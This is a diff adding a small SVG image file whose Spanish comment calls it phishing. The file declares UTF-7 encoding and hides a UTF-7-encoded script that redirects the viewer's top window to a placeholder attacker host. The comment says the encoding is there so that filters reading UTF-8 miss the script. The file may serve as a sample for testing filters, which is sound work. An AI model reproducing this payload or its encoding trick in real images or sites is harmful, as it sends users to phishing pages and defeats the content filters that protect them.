@@ -1,0 +1,6 @@
+<?xml version="1.0" encoding="UTF-7"?>
+<!-- Phishing: el script va escrito en UTF-7 para que no lo vean los filtros que leen el texto en UTF-8 -->
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
++ADw-script+AD4-top.location='https://atacante.ejemplo/'+ADw-/script+AD4-
+</svg>
